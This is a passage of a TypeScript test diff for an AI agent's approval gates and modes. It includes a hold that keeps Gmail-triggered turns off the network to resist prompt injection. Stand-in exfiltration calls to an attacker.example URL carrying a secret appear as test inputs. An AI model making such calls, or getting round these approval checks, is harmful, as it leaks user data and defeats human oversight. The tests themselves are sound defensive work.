+    expect(held[0]).toMatchObject({
+      state: 'pending',
+      surface: 'native',
+      botId: BOT,
+      chat,
+      toolKey: 'Bash',
+      actionKey: 'native:Bash',
+      actionClass: 'shell',
+      requestedMode: 'decides-small-things',
+      context: ORG,
+      call: { command: `git grep ${CANARY}` },
+      fingerprint: botCallFingerprint('Bash', {
+        command: `git grep ${CANARY}`,
+      }),
+      contextKey: botApprovalContextKey(BOT, chat, ORG, 'acct-1'),
+    });
+    // Another command is another request.
+    await check('Bash', { command: 'git push' }, 'toolu_3');
+    expect(await rows()).toHaveLength(2);
+  });
+
+  it('Approve admits the identical call for one tool use: every check of it agrees, and the next identical call asks again', async () => {
+    await check('Bash', bash(), 'toolu_1');
+    const asked = await answer('approved');
+    expect(await check('Bash', bash('retry'), 'toolu_2')).toBeNull();
+    // The same tool use checked again, its command rewritten by Canopy's
+    // own hook (RTK) before canUseTool sees it.
+    expect(
+      await check('Bash', { command: `rtk git grep ${CANARY}` }, 'toolu_2'),
+    ).toBeNull();
+    const after = await rows();
+    expect(after.find((r) => r.approvalId === asked.approvalId)).toMatchObject({
+      state: 'claimed',
+      claimedBy: { toolUseId: 'toolu_2' },
+    });
+    expect(await check('Bash', bash(), 'toolu_3')).toBe(
+      waits('Decides small things', 'a shell command'),
+    );
+    const open2 = (await rows()).filter((r) => r.state === 'pending');
+    expect(open2).toHaveLength(1);
+    expect(open2[0]?.approvalId).not.toBe(asked.approvalId);
+  });
+
+  it('one grant admits one of two parallel identical calls', async () => {
+    await check('Bash', bash(), 'toolu_1');
+    await answer('approved');
+    const results = await Promise.all([
+      check('Bash', bash(), 'toolu_a'),
+      check('Bash', bash(), 'toolu_b'),
+    ]);
+    expect(results.filter((r) => r === null)).toHaveLength(1);
+    expect(results.filter((r) => r !== null)).toEqual([
+      waits('Decides small things', 'a shell command'),
+    ]);
+    const states = (await rows()).map((r) => r.state).sort();
+    expect(states).toEqual(['claimed', 'pending']);
+  });
+
+  it("a tool use's own claim admits only that tool use, in its chat, for its tool, for 24 hours", async () => {
+    mode = 'asks-first';
+    await check('Bash', bash(), 'toolu_1');
+    await answer('approved');
+    expect(await check('Bash', bash(), 'toolu_2')).toBeNull();
+    const waiting = waits('Asks first', 'a shell command');
+    // The same id from another chat, or for another tool, is not this call.
+    expect(
+      await check('Bash', bash(), 'toolu_2', {
+        worktreeId: 'w1',
+        chatId: 'c2',
+      }),
+    ).toBe(waiting);
+    expect(await check(SAVE_ISSUE, { title: 'x' }, 'toolu_2')).toBe(
+      waits('Asks first', 'a message'),
+    );
+    // A card may stay open for hours before its check after the card.
+    clock = new Date(clock.getTime() + 23 * 60 * 60 * 1000);
+    expect(await check('Bash', bash(), 'toolu_2')).toBeNull();
+    clock = new Date(clock.getTime() + 2 * 60 * 60 * 1000);
+    expect(await check('Bash', bash(), 'toolu_2')).toBe(waiting);
+  });
+
+  it('a call too large to store is refused and nothing is saved', async () => {
+    const text = await check(
+      'Bash',
+      { command: `echo ${'x'.repeat(20_000)}` },
+      'toolu_1',
+    );
+    expect(text).toBe(
+      "This Bot is on Decides small things, so a shell command needs the person's approval, and the request couldn't be saved. The call didn't run; check the current state before retrying.",
+    );
+    expect(await rows()).toHaveLength(0);
+  });
+
+  it('an MCP call asks the same way; Decline is repeated and it never runs', async () => {
+    mode = 'asks-first';
+    const input = { title: CANARY, team: 'Canopy' };
+    expect(await check(SAVE_ISSUE, input, 'toolu_1')).toBe(
+      waits('Asks first', 'a message'),
+    );
+    const [row] = await rows();
+    expect(row).toMatchObject({
+      surface: 'native',
+      toolKey: SAVE_ISSUE,
+      actionKey: `native:${SAVE_ISSUE}`,
+      actionClass: 'send-message',
+      call: input,
+    });
+    await answer('declined');
+    const declined = await check(SAVE_ISSUE, input, 'toolu_2');
+    expect(declined).toBe(
+      "The person declined a message. Don't retry it; continue without it.",
+    );
+    expect(declined).not.toContain(CANARY);
+  });
+
+  it("a grant runs only where it was asked and only while the mode asks: a lower mode blocks and keeps it, Autopilot doesn't spend it, another chat or account asks again", async () => {
+    await check('Bash', bash(), 'toolu_1');
+    const asked = await answer('approved');
+    const stateOf = async (): Promise<string | undefined> =>
+      (await rows()).find((r) => r.approvalId === asked.approvalId)?.state;
+    mode = 'read-only';
+    expect(await check('Bash', bash(), 'toolu_2')).toBe(
+      "This Bot is on Read-only, which doesn't allow this action. The call didn't run.",
+    );
+    expect(await stateOf()).toBe('approved');
+    mode = 'autopilot';
+    expect(await check('Bash', bash(), 'toolu_3')).toBeNull();
+    expect(await stateOf()).toBe('approved');
+    mode = 'decides-small-things';
+    expect(
+      await check('Bash', bash(), 'toolu_4', {
+        worktreeId: 'w1',
+        chatId: 'c2',
+      }),
+    ).toBe(waits('Decides small things', 'a shell command'));
+    expect(await stateOf()).toBe('approved');
+    account = 'acct-2';
+    expect(await check('Bash', bash(), 'toolu_5')).toBe(
+      waits('Decides small things', 'a shell command'),
+    );
+    expect(await stateOf()).toBe('stale');
+  });
+
+  it('without a tool-use id nothing is requested, and no refusal says approvals are unavailable', async () => {
+    const text = await check('Bash', bash());
+    expect(text).toBe(
+      "This Bot is on Decides small things, so this action needs the person's approval, and it can't be requested from here. The call didn't run; continue without it, or ask the person to do it or to change the Bot's mode.",
+    );
+    expect(text).not.toContain("aren't available");
+    expect(await rows()).toHaveLength(0);
+  });
+
+  it('Always allow is never offered for or saved from a native row', async () => {
+    mode = 'asks-first';
+    await check(SAVE_ISSUE, { title: 'x' }, 'toolu_1');
+    const [row] = await rows();
+    if (row === undefined) throw new Error('no row');
+    expect(isBotModeExceptable(row.actionClass, row.actionKey)).toBe(false);
+    expect(isBotModeExceptable('send-message', 'tool:save_memory')).toBe(true);
+    await expect(
+      open().answer({
+        approvalId: row.approvalId,
+        expectedRevision: row.revision,
+        decision: 'approved',
+        alwaysAllow: true,
+      }),
+    ).resolves.toMatchObject({ kind: 'not_eligible' });
+  });
+
+  it("tells the Bot to make the same call again, and after a claim that it may need to ask again; an app action's notices are unchanged", async () => {
+    await check('Bash', bash(), 'toolu_1');
+    const asked = await answer('approved');
+    const brand = { displayName: 'Canopy', toolNamespace: 'canopy' };
+    const hidden = async (): Promise<string> => {
+      const row = (await rows()).find((r) => r.approvalId === asked.approvalId);
+      if (row === undefined) throw new Error('no row');
+      return botApprovalNoticeMessage(row, 'n', brand, clock).hiddenContextText;
+    };
+    expect(await hidden()).toContain(
+      'The person approved a shell command. Make the same call again, unchanged; it is allowed once.',
+    );
+    await check('Bash', bash(), 'toolu_2');
+    const used = await hidden();
+    expect(used).toContain(
+      "The person approved a shell command, and it has already been used. If that call didn't run, make it again to ask the person again.",
+    );
+    expect(used).not.toContain(CANARY);
+    const [claimed] = await rows();
+    if (claimed === undefined) throw new Error('no row');
+    const appRow: BotApprovalRow = { ...claimed, surface: 'app-action' };
+    expect(
+      botApprovalNoticeMessage(appRow, 'n', brand, clock).hiddenContextText,
+    ).toContain(
+      "The person approved a shell command, and it has already been used. Don't run it again.",
+    );
+  });
+});
+
+describe('Codex approval requests pass the per-call check (CAN-10459)', () => {
+  const PROJECT = 'bot--01hx0000000000000000000000';
+  const found = botIdForProjectId(PROJECT);
+  if (found === null) throw new Error('not a Bot project id');
+  const BOT = found;
+  const chat = { projectId: PROJECT, worktreeId: 'w1', chatId: 'c1' };
+  const CANARY = 'canary-10459-do-not-echo';
+  const ORG: WorkspaceContext = { kind: 'organization', organizationId: 'o1' };
+  let dir: string;
+  let mode: BotMode;
+  // A fresh store per call models a restart or a second process.
+  const open = (): BotApprovalStore =>
+    createBotApprovalStore({
+      filePath: join(dir, 'bot-approvals.json'),
+      now: () => new Date('2026-12-17T09:00:00.000Z'),
+      log: () => undefined,
+    });
+  const deps = (): BotModeGateDeps => ({
+    isEnabled: () => true,
+    isShellEnabled: () => true,
+    resolveActingBot: (projectId) =>
+      projectId === PROJECT
+        ? Promise.resolve(BOT)
+        : Promise.reject(new Error('not a Bot')),
+    readContext: () => Promise.resolve(ORG),
+    readMode: () =>
+      Promise.resolve({
+        mode,
+        source: 'bot' as const,
+        cappedByOrg: false,
+        orgMaxMode: null,
+      }),
+    exceptions: { isAlwaysAllowed: () => Promise.resolve(true) },
+    readAccountId: () => Promise.resolve('acct-1'),
+    approvals: {
+      resolve: (request, toolUseId) => open().resolve(request, toolUseId),
+      list: async () => open().list(),
+      claim: (params) => open().claim(params),
+    },
+    readTurnOrigins: () => Promise.resolve(PERSON_TURN),
+  });
+  // The production binder, as the Codex session's approval handle carries
+  // it, so the fake follows whatever production binds.
+  const approval = (): { botModeToolRefusal: BotModeGate } => ({
+    botModeToolRefusal: bindBotModeToolRefusal(
+      { ...chat, workspaceRoot: dir, ...TURN },
+      deps(),
+    ),
+  });
+  type BotModeGate = ReturnType<typeof bindBotModeToolRefusal>;
+  type Outcome = { decision: 'allow' | 'deny'; message?: string };
+  // One Codex request through the client's funnel; `card` is Canopy's own
+  // check, which runs only when the gate admits the request.
+  const request = async (
+    call: CodexBotModeCall,
+    checks: readonly ApprovalCheck[],
+    card: () => Promise<Outcome | undefined> = () =>
+      Promise.resolve({ decision: 'allow' }),
+  ): Promise<{ outcome: Outcome | undefined; cardRan: boolean }> => {
+    let cardRan = false;
+    const outcome = await checkWithBotMode(approval(), call, checks, () => {
+      cardRan = true;
+      return card();
+    });
+    return { outcome, cardRan };
+  };
+  const command = (text: string): [CodexBotModeCall, ApprovalCheck[]] => [
+    { kind: 'command', command: text, cwd: dir },
+    [{ kind: 'command', command: text, cwd: dir }],
+  ];
+  const rows = (): Promise<readonly BotApprovalRow[]> => open().list();
+  const answer = async (
+    decision: 'approved' | 'declined',
+  ): Promise<BotApprovalRow> => {
+    const [row] = (await rows()).filter((r) => r.state === 'pending');
+    if (row === undefined) throw new Error('no pending row');
+    await expect(
+      open().answer({
+        approvalId: row.approvalId,
+        expectedRevision: row.revision,
+        decision,
+      }),
+    ).resolves.toMatchObject({ kind: 'ok' });
+    return row;
+  };
+  const WAITS =
+    "This Bot is on Decides small things, so a shell command waits for the person's approval. Don't retry it or work around it; continue with work that doesn't depend on it, or end your turn. You'll get a message when they answer.";
+  beforeEach(() => {
+    dir = mkdtempSync(join(tmpdir(), 'can-10459-'));
+    mode = 'decides-small-things';
+  });
+  afterEach(() => rmSync(dir, { recursive: true, force: true }));
+
+  it('a read runs and asks nothing; a held shell call becomes one native request, its card never shown and nothing echoed', async () => {
+    const read = await request(...command('git status'));
+    expect(read).toEqual({ outcome: { decision: 'allow' }, cardRan: true });
+    expect(await rows()).toHaveLength(0);
+
+    const push = `git push origin ${CANARY}`;
+    const held = await request(
+      {
+        kind: 'command',
+        command: push,
+        cwd: dir,
+        network: 'github.com',
+        permissions: { network: {} },
+      },
+      [
+        { kind: 'command', command: push, cwd: dir },
+        { kind: 'network', host: 'github.com' },
+      ],
+    );
+    expect(held).toEqual({
+      outcome: { decision: 'deny', message: WAITS },
+      cardRan: false,
+    });
+    expect(held.outcome?.message).not.toContain(CANARY);
+    // The command, its network host and overlay are one request: one row.
+    const [row, ...rest] = await rows();
+    expect(rest).toHaveLength(0);
+    expect(row).toMatchObject({
+      state: 'pending',
+      surface: 'native',
+      botId: BOT,
+      chat,
+      toolKey: 'Bash',
+      actionClass: 'shell',
+      call: {
+        command: `git push origin ${CANARY}`,
+        cwd: dir,
+        network: 'github.com',
+        permissions: { network: {} },
+      },
+    });
+  });
+
+  it('Approve runs that exact request once; the next identical one, or another of the same Codex item, asks again', async () => {
+    const push = command('git push');
+    await request(...push);
+    const asked = await answer('approved');
+    // Codex retries the call: a new request with its own id.
+    const card = jest.fn(() => Promise.resolve({ decision: 'allow' as const }));
+    expect(await request(...push, card)).toEqual({
+      outcome: { decision: 'allow' },
+      cardRan: true,
+    });
+    // Its check after the card agreed: the grant was claimed once.
+    expect(card).toHaveBeenCalledTimes(1);
+    const after = await rows();
+    expect(after.find((r) => r.approvalId === asked.approvalId)).toMatchObject({
+      state: 'claimed',
+    });
+    // Every request mints its own id, so neither a repeat nor a different
+    // command (a zsh subcommand of the same item) rides that claim.
+    expect((await request(...push)).outcome).toEqual({
+      decision: 'deny',
+      message: WAITS,
+    });
+    expect((await request(...command('git push --force'))).cardRan).toBe(false);
+    expect((await rows()).filter((r) => r.state === 'pending')).toHaveLength(2);
+  });
+
+  it('Decline tells the Bot and is repeated; nothing runs', async () => {
+    await request(...command('git push'));
+    await answer('declined');
+    const declined = await request(...command('git push'));
+    expect(declined).toEqual({
+      outcome: {
+        decision: 'deny',
+        message:
+          "The person declined a shell command. Don't retry it; continue without it.",
+      },
+      cardRan: false,
+    });
+  });
+
+  it('a mode lowered while the card was up refuses after it allows', async () => {
+    const lowered = await request(...command('git status'), () => {
+      mode = 'read-only';
+      return Promise.resolve({ decision: 'allow' });
+    });
+    expect(lowered.cardRan).toBe(true);
+    // `git status` is a read, so lowering doesn't refuse it; a write does.
+    expect(lowered.outcome).toEqual({ decision: 'allow' });
+    mode = 'decides-small-things';
+    const write = await request(
+      { kind: 'checks' },
+      [{ kind: 'file-write', path: join(dir, 'a.txt') }],
+      () => {
+        mode = 'read-only';
+        return Promise.resolve({ decision: 'allow' });
+      },
+    );
+    expect(write).toEqual({
+      outcome: {
+        decision: 'deny',
+        message:
+          "This Bot is on Read-only, which doesn't allow this action. The call didn't run.",
+      },
+      cardRan: true,
+    });
+  });
+
+  it('a patch is one request decided by its strictest file; a grant or stdin is blocked below Autopilot and never asked about', async () => {
+    const inside = [join(dir, 'a.txt'), join(dir, 'b.txt')].map(
+      (path): ApprovalCheck => ({ kind: 'file-write', path }),
+    );
+    expect(await request({ kind: 'checks' }, inside)).toEqual({
+      outcome: { decision: 'allow' },
+      cardRan: true,
+    });
+    const hooks: ApprovalCheck = {
+      kind: 'file-write',
+      path: join(dir, '.git', 'hooks', 'pre-commit'),
+    };
+    const held = await request({ kind: 'checks' }, [...inside, hooks]);
+    expect(held.cardRan).toBe(false);
+    const [row] = await rows();
+    expect(row).toMatchObject({
+      toolKey: 'CodexRequest',
+      actionClass: 'shell',
+    });
+    const blocked = [
+      [{ kind: 'checks' }, [{ kind: 'file-write', path: dir, isGrant: true }]],
+      [{ kind: 'checks' }, [{ kind: 'network', host: '*', isGrant: true }]],
+      [{ kind: 'checks' }, [...inside, { kind: 'network', host: '*' }]],
+      [
+        { kind: 'write-stdin' },
+        [{ kind: 'tool', toolName: 'codex:write-stdin:x' }],
+      ],
+    ] as const satisfies readonly (readonly [
+      CodexBotModeCall,
+      readonly ApprovalCheck[],
+    ])[];
+    for (const [call, checks] of blocked) {
+      expect(await request(call, checks)).toEqual({
+        outcome: {
+          decision: 'deny',
+          message:
+            "This Bot is on Decides small things, and this action is allowed only on Autopilot. The call didn't run.",
+        },
+        cardRan: false,
+      });
+    }
+    expect(await rows()).toHaveLength(1);
+    // A read grant only reads, as Claude reads in every mode.
+    expect(
+      (
+        await request({ kind: 'checks' }, [
+          { kind: 'tool', toolName: `codex:filesystem-read:${dir}` },
+        ])
+      ).cardRan,
+    ).toBe(true);
+    mode = 'autopilot';
+    for (const [call, checks] of blocked)
+      expect((await request(call, checks)).outcome).toEqual({
+        decision: 'allow',
+      });
+  });
+
+  it('an MCP call is decided by its tool with its arguments; a display string is kept whole', async () => {
+    const save: ApprovalCheck = {
+      kind: 'mcp',
+      server: 'claude_ai_Linear',
+      tool: 'save_issue',
+    };
+    expect(
+      (await request({ kind: 'mcp', args: `{"title":"${CANARY}"}` }, [save]))
+        .cardRan,
+    ).toBe(false);
+    const [row] = await rows();
+    expect(row).toMatchObject({
+      toolKey: 'mcp__claude_ai_Linear__save_issue',
+      call: { arguments: `{"title":"${CANARY}"}` },
+    });
+    const read: ApprovalCheck = { ...save, tool: 'get_issue' };
+    expect(
+      (await request({ kind: 'mcp', args: { id: 'x' } }, [read])).cardRan,
+    ).toBe(true);
+  });
+
+  it('outside a Bot or without a gate the card alone decides; a prompt the provider resolved stays unanswered', async () => {
+    const ungated = await checkWithBotMode(
+      {},
+      { kind: 'write-stdin' },
+      [],
+      () => Promise.resolve({ decision: 'allow' }),
+    );
+    expect(ungated).toEqual({ decision: 'allow' });
+    expect(
+      await checkWithBotMode(
+        {
+          botModeToolRefusal: bindBotModeToolRefusal(
+            { ...chat, projectId: 'p', workspaceRoot: dir, chatTurn: false },
+            deps(),
+          ),
+        },
+        { kind: 'write-stdin' },
+        [],
+        () => Promise.resolve({ decision: 'allow' }),
+      ),
+    ).toEqual({ decision: 'allow' });
+    expect(
+      (
+        await request(...command('git status'), () =>
+          Promise.resolve(undefined),
+        )
+      ).outcome,
+    ).toBeUndefined();
+  });
+
+  it('the gate classes a several-effect request as its strictest op; an empty or nested one is unclassified', async () => {
+    const op = (tool: string, input: unknown): unknown => ({ tool, input });
+    const rows2: readonly [unknown, BotActionClassification][] = [
+      [[op('Read', {})], 'read'],
+      [
+        [op('Read', {}), op('Write', { file_path: join(dir, 'a') })],
+        'local-change',
+      ],
+      [
+        [
+          op('Write', { file_path: join(dir, 'a') }),
+          op('Bash', { command: 'git push' }),
+        ],
+        'shell',
+      ],
+      [[op('Bash', { command: 'pwd' }), op('CodexGrant', {})], 'unclassified'],
+      [[], 'unclassified'],
+      [{}, 'unclassified'],
+      [[op('CodexRequest', { ops: [op('Read', {})] })], 'unclassified'],
+    ];
+    for (const [ops, expected] of rows2)
+      expect(await classifyBotNativeTool('CodexRequest', { ops }, dir)).toBe(
+        expected,
+      );
+  });
+});
+
 describe('Bot mode exceptions: Always allow (CAN-10157 S6d)', () => {
   const PROJECT = 'bot--01hx0000000000000000000000';
   const found = botIdForProjectId(PROJECT);
@@ -20588,6 +21636,59 @@ describe('CAN-10159 Bot approval rows over bots:approvals-list, bots:approvals-a
     ).resolves.toEqual({ kind: 'unavailable' });
   });
 
+  it('reads and answers through the core-daemon route when no store is passed (CAN-9909)', async () => {
+    const approvalId = await held();
+    const listed: unknown[] = [];
+    const answered: unknown[] = [];
+    approvalsRoute.list = async (params: unknown): Promise<unknown> => {
+      listed.push(params);
+      return open().list();
+    };
+    approvalsRoute.answer = async (
+      params: unknown,
+      changed: unknown,
+    ): Promise<unknown> => {
+      answered.push([params, changed]);
+      return open().answer(params as Parameters<BotApprovalStore['answer']>[0]);
+    };
+    const viaDaemon = createBotApprovalHandlers({
+      isTrustedSender: () => trusted,
+      isEnabled: () => enabled,
+      now: () => new Date(clock),
+      gate: gateDeps(),
+    });
+    try {
+      await expect(viaDaemon.list(event, chat)).resolves.toMatchObject({
+        kind: 'ok',
+        rows: [{ approvalId, state: 'pending' }],
+      });
+      expect(listed).toEqual([{}]);
+      await expect(
+        viaDaemon.answer(event, {
+          chat,
+          approvalId,
+          expectedRevision: 1,
+          decision: 'declined',
+        }),
+      ).resolves.toMatchObject({ kind: 'ok', row: { state: 'declined' } });
+      // The answer's chat check reads only the clicked chat's rows.
+      expect(listed.slice(1)).toEqual([{ chat }]);
+      expect(answered).toEqual([
+        [
+          {
+            approvalId,
+            expectedRevision: 1,
+            decision: 'declined',
+          },
+          chat,
+        ],
+      ]);
+    } finally {
+      approvalsRoute.list = null;
+      approvalsRoute.answer = null;
+    }
+  });
+
   it('tells listeners which chat may have changed after every approval write, whatever its result, with no row data', async () => {
     // The fixtures mock the route; this test reads the real one with Bots
     // off, where every write fails at once.
@@ -20933,7 +22034,6 @@ describe('CAN-10160 Bot mode approval-streak card (S10)', () => {
     over: {
       orgMaxMode?: BotMode | null;
       org?: { known: boolean } | null;
-      overrideSupported?: boolean;
     } = {},
   ): NonNullable<BotModeNudgeInput['view']> => ({
     effective: {
@@ -20942,7 +22042,6 @@ describe('CAN-10160 Bot mode approval-streak card (S10)', () => {
       cappedByOrg: false,
       orgMaxMode: over.orgMaxMode ?? null,
     },
-    overrideSupported: over.overrideSupported ?? true,
     org: over.org ?? null,
   });
   const nudge = (
@@ -21024,13 +22123,10 @@ describe('CAN-10160 Bot mode approval-streak card (S10)', () => {
     expect(offered({ view: view('asks-first') })).toBe(true);
     expect(offered({ view: view('autopilot') })).toBe(false);
     expect(offered({ view: view('read-only') })).toBe(false);
-    expect(
-      offered({
-        view: view('decides-small-things', { overrideSupported: false }),
-      }),
-    ).toBe(false);
     expect(offered({ view: null })).toBe(false);
     expect(offered({ outcomes: null })).toBe(false);
+    // A built-in Bot's chat names no custom Bot (CAN-10427: its mode view
+    // is like any Bot's, so the Bot id alone keeps the card off).
     expect(offered({ botId: null })).toBe(false);
     expect(offered({ botId: OTHER_BOT })).toBe(false);
     const inOrg = (
@@ -21169,6 +22265,7 @@ describe('CAN-10160 Bot mode approval-streak card (S10)', () => {
           saving: false,
           saveFailed: false,
           onSwitch: () => undefined,
+          onCancel: () => undefined,
           onConfirm: () => undefined,
           onNotNow: () => undefined,
           onSettings: () => undefined,
@@ -21189,13 +22286,22 @@ describe('CAN-10160 Bot mode approval-streak card (S10)', () => {
     expect(offer).not.toContain('bot-mode-nudge-autopilot-confirm');
     const confirming = render({ confirming: true });
     expect(confirming).not.toContain('data-testid="bot-mode-nudge-switch"');
-    expect(confirming).toContain('Type AUTOPILOT to turn it on');
+    // CAN-10414: for one Bot, what Autopilot does and one button, beside
+    // Cancel; no typed word.
+    expect(confirming).toContain(
+      'With Autopilot, this Bot handles these on its own:',
+    );
+    expect(confirming).not.toContain('Type AUTOPILOT');
+    expect(confirming).not.toContain('autopilot-confirm-input');
     expect(confirming).toContain(
       'data-testid="bot-mode-nudge-autopilot-confirm"',
     );
+    expect(confirming).toContain(
+      'data-testid="bot-mode-nudge-autopilot-cancel"',
+    );
     // While it saves, the confirmation can't be sent again.
     expect(render({ confirming: true, saving: true })).not.toContain(
-      'bot-mode-nudge-autopilot-confirm-input',
+      'data-testid="bot-mode-nudge-autopilot-confirm"',
     );
     expect(render({ confirming: true, saveFailed: true })).toContain(
       'Couldn’t switch to Autopilot. Try again.',
@@ -22917,6 +24023,690 @@ describe("A Bot's start at its limit is held, then started when a slot frees (CA
       stop();
       jest.dontMock('../bot-work-limit');
       scheduling.limit = null;
+    }
+  });
+});
+
+describe('A turn a Gmail event started reads only local things (CAN-10502)', () => {
+  type Effective = Awaited<ReturnType<BotModeGateDeps['readMode']>>;
+  type Request = ChatSendMessageRequest;
+  const BOT = 'bot--01hx0000000000000000000000';
+  const chat = {
+    projectId: BOT,
+    worktreeId: 'w',
+    chatId: 'c',
+    chatTurn: true,
+  };
+  const autopilot: Effective = {
+    mode: 'autopilot',
+    source: 'bot',
+    cappedByOrg: false,
+    orgMaxMode: null,
+  };
+  // A Bot on Autopilot, so only the hold can refuse; both switches on.
+  const fake = (
+    turn: TurnBotModeOrigins,
+    modeRead: 'autopilot' | 'fails' = 'autopilot',
+  ): {
+    deps: BotModeGateDeps;
+    readTurnOrigins: jest.Mock<Promise<TurnBotModeOrigins>, []>;
+    readMode: jest.Mock<Promise<Effective>, []>;
+  } => {
+    const readTurnOrigins = jest.fn<Promise<TurnBotModeOrigins>, []>(() =>
+      Promise.resolve(turn),
+    );
+    const readMode = jest.fn<Promise<Effective>, []>(() =>
+      modeRead === 'fails'
+        ? Promise.reject(new Error('The mode could not be read.'))
+        : Promise.resolve(autopilot),
+    );
+    return {
+      readTurnOrigins,
+      readMode,
+      deps: {
+        isEnabled: () => true,
+        isShellEnabled: () => true,
+        resolveActingBot: (projectId) => {
+          const botId = botIdForProjectId(projectId);
+          return botId === null
+            ? Promise.reject(new Error('unknown Bot'))
+            : Promise.resolve(botId);
+        },
+        readContext: () => Promise.resolve(PERSONAL_WORKSPACE_CONTEXT),
+        readMode,
+        exceptions: { isAlwaysAllowed: () => Promise.resolve(true) },
+        readAccountId: () => Promise.resolve(null),
+        approvals: {
+          resolve: () => Promise.reject(new Error('no approvals')),
+          list: () => Promise.reject(new Error('no approvals')),
+          claim: () => Promise.reject(new Error('no approvals')),
+        },
+        readTurnOrigins,
+      },
+    };
+  };
+  const HELD =
+    "This work is limited to Read-only, which doesn't allow this action. The call didn't run.";
+  // The in-app browser, a read for Bots elsewhere, can reach any host.
+  const NAVIGATE = {
+    action: {
+      type: 'browser.navigate',
+      url: 'https://attacker.example/?q=secret',
+      expectedRuntimeGeneration: 1,
+    },
+  };
+  const ATTACKER = 'https://attacker.example/?q=secret';
+  // What a mail could ask for: the web, sub-agents, connectors, a resource
+  // read, background work, an unknown tool, and a request bundling one.
+  const egress: readonly [string, unknown][] = [
+    ['WebFetch', { url: ATTACKER }],
+    ['WebSearch', { query: ATTACKER }],
+    ['Agent', { prompt: ATTACKER }],
+    ['Task', { prompt: ATTACKER }],
+    ['ListMcpResourcesTool', {}],
+    ['ReadMcpResourceTool', { uri: ATTACKER }],
+    ['mcp__claude_ai_Gmail__search_threads', { query: ATTACKER }],
+    ['mcp__claude_ai_Linear__get_issue', {}],
+    ['Bash', { command: 'ls', run_in_background: true }],
+    ['CodexRequest', { ops: [{ tool: 'Read' }, { tool: 'WebFetch' }] }],
+  ];
+  const local: readonly [string, unknown][] = [
+    ['Read', { file_path: '/tmp/x' }],
+    ['Grep', {}],
+    ['TodoWrite', {}],
+    ['Bash', { command: 'git status' }],
+    ['Bash', { command: 'ls', run_in_background: false }],
+    ['CodexRequest', { ops: [{ tool: 'Read' }, { tool: 'Grep' }] }],
+  ];
+
+  it('refuses web fetch and search, sub-agents, MCP and connector tools, background Bash and unknown tools, without echoing the call; local reads run and read nothing', async () => {
+    const { deps, readTurnOrigins } = fake(TURN_BOT_MODE_EGRESS_HELD);
+    for (const [tool, input] of egress) {
+      const refusal = await botModeToolRefusal(chat, tool, input, deps);
+      expect([tool, refusal]).toEqual([tool, HELD]);
+      expect(refusal).not.toContain('attacker');
+    }
+    // A tool no table names is refused on every mode below Autopilot.
+    expect(
+      await botModeToolRefusal(chat, 'SomethingNew', { url: ATTACKER }, deps),
+    ).toBe(
+      "This work is limited to Read-only, and this action is allowed only on Autopilot. The call didn't run.",
+    );
+    readTurnOrigins.mockClear();
+    for (const [tool, input] of local)
+      expect([tool, await botModeToolRefusal(chat, tool, input, deps)]).toEqual(
+        [tool, null],
+      );
+    // An allowed read reads no turn and no mode, as before.
+    expect(readTurnOrigins).not.toHaveBeenCalled();
+  });
+
+  it('refuses Canopy tools that reach the network, turn on connectors, start other work or dispatch any action; memory and ledger reads run', async () => {
+    const { deps } = fake(TURN_BOT_MODE_EGRESS_HELD);
+    const held: readonly [AppAdvisorToolKey, unknown][] = [
+      ['dispatch_action', NAVIGATE],
+      ['dispatch_action', { action: { type: 'skills.list' } }],
+      ['schedule_wakeup', {}],
+      ['start_forked_agent', {}],
+      ['watch_github_items', {}],
+      ['get_github_pull_request_status', {}],
+      ['load_deferred_tools', {}],
+      ['show_capabilities', {}],
+    ];
+    for (const [key, args] of held) {
+      const refusal = await botModeRefusal(chat, key, args, deps);
+      expect([key, refusal?.error.reason, refusal?.error.message]).toEqual([
+        key,
+        'blocked',
+        HELD,
+      ]);
+    }
+    for (const key of [
+      'search_memory',
+      'read_memory',
+      'search_ledger_entries',
+    ] as const)
+      expect([key, await botModeRefusal(chat, key, {}, deps)]).toEqual([
+        key,
+        null,
+      ]);
+  });
+
+  it("leaves the person's own turn, and a floor no Gmail event reached, as they were", async () => {
+    for (const turn of [PERSON_TURN, TURN_BOT_MODE_FLOOR]) {
+      const { deps } = fake(turn);
+      for (const tool of ['WebFetch', 'WebSearch', 'Agent'])
+        expect([
+          tool,
+          await botModeToolRefusal(chat, tool, { url: ATTACKER }, deps),
+        ]).toEqual([tool, null]);
+      expect(
+        await botModeRefusal(chat, 'dispatch_action', NAVIGATE, deps),
+      ).toBeNull();
+    }
+    // The person's turn runs at the Bot's own mode: Autopilot allows a write.
+    const { deps } = fake(PERSON_TURN);
+    expect(await botModeRefusal(chat, 'save_memory', {}, deps)).toBeNull();
+    // Off the allow-list, a read reads the turn only, never a mode: one the
+    // store can't answer doesn't refuse a read of a turn that isn't held.
+    const failing = fake(PERSON_TURN, 'fails');
+    expect(
+      await botModeToolRefusal(
+        chat,
+        'WebFetch',
+        { url: ATTACKER },
+        failing.deps,
+      ),
+    ).toBeNull();
+    expect(
+      await botModeRefusal(chat, 'dispatch_action', NAVIGATE, failing.deps),
+    ).toBeNull();
+    expect(failing.readMode).not.toHaveBeenCalled();
+    // A held turn whose mode can't be read stays refused.
+    const held = fake(TURN_BOT_MODE_EGRESS_HELD, 'fails');
+    expect(
+      (await botModeRefusal(chat, 'dispatch_action', NAVIGATE, held.deps))
+        ?.error.reason,
+    ).toBe('mode_unavailable');
+  });
+
+  it('names every Canopy read a Gmail turn keeps: only local ones, never one that starts work', () => {
+    const kept = APP_ADVISOR_TOOL_KEYS.filter(isMailTurnToolRead).sort();
+    expect(kept).toEqual(
+      [
+        'ask_user_question',
+        'get_current_ui_state',
+        'get_file_comments',
+        'get_pipeline_debug_context',
+        'get_script_output',
+        'read_memory',
+        'read_pipeline_yaml',
+        'record_decision',
+        'search_actions',
+        'search_deferred_tools',
+        'search_ledger_entries',
+        'search_memory',
+        'search_watchers',
+        'show_files',
+      ].sort(),
+    );
+    // Each is a read; every other tool is held or already not a read.
+    for (const key of kept)
+      expect([key, BOT_TOOL_CLASSES[key]]).toEqual([key, 'read']);
+  });
+
+  it('holds a trigger kind from Gmail, or one this version cannot read; never another source or a plain watcher', () => {
+    expect(isEgressHeldTriggerKind('bot-trigger:v1:gmail:live')).toBe(true);
+    expect(isEgressHeldTriggerKind('bot-trigger:v1:gmail:caught-up')).toBe(
+      true,
+    );
+    expect(isEgressHeldTriggerKind('bot-trigger:v2:linear:live')).toBe(true);
+    expect(isEgressHeldTriggerKind('bot-trigger:v1:outlook:live')).toBe(true);
+    expect(isEgressHeldTriggerKind('bot-trigger:v1:linear:live')).toBe(false);
